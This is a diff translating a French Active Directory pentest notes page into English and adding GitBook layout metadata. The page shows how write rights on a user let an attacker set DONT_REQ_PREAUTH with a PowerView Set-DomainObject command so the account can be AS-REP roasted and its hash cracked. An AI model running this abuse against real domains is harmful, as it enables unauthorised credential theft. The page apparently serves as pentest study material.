@@ -1,14 +1,34 @@
 ---
+description: >-
+  Active Directory security notes for Enable AS-REP vulnerability via ACL, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
 icon: ticket
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Activer la vulnérabilité AS-REP via une ACL
+# Enable AS-REP vulnerability via ACL
 
-### Principe
+### Principle
 
-Dans certains cas, un utilisateur n’a pas l’option `Do not require Kerberos preauthentication`.
+In some cases, a user does not have the `Do not require Kerberos preauthentication` option.
 
-Mais si on possède des droits d’écriture sur cet utilisateur, par exemple :
+But if we have write rights on this user, for example:
 
 ```bash
 GenericAll
@@ -16,19 +36,19 @@ GenericWrite
 WriteAllProperties
 ```
 
-on peut modifier son attribut `userAccountControl`.
+we can modify its attribute `userAccountControl`.
 
 <figure><img src="../../.gitbook/assets/{FAC8EB71-B662-4726-80F7-FD8BCC583B8E}.png" alt=""><figcaption></figcaption></figure>
 
-### Exemple avec `astrid.niki`
+### Example with `astrid.niki`
 
-L'utilisateur `user1` possède un droit d’écriture sur :
+The user `user1` has write permission on:
 
 ```bash
 astrid.niki
 ```
 
-On active alors l’option `DONT_REQ_PREAUTH` avec PowerView :
+We then activate the `DONT_REQ_PREAUTH` option with PowerView:
 
 {% code overflow="wrap" %}
 ```powershell
@@ -38,9 +58,9 @@ Set-DomainObject -Identity astrid.niki -XOR @{useraccountcontrol=4194304}
 
 <figure><img src="../../.gitbook/assets/{771DF3D4-D4B7-4E41-91EA-1D62ABE0982B}.png" alt=""><figcaption></figcaption></figure>
 
-### Relancer AS-REP Roasting
+### Restart AS-REP Roasting
 
-Après modification, l’utilisateur apparaît dans les résultats :
+After modification, the user appears in the results:
 
 {% code overflow="wrap" %}
 ```powershell
@@ -50,7 +70,7 @@ Après modification, l’utilisateur apparaît dans les résultats :
 
 <figure><img src="../../.gitbook/assets/{712BE102-1190-4BE4-99C1-41C50FD86EBD}.png" alt=""><figcaption></figcaption></figure>
 
-Puis on cracke le hash :
+Then we crack the hash:
 
 {% code overflow="wrap" %}
 ```bash
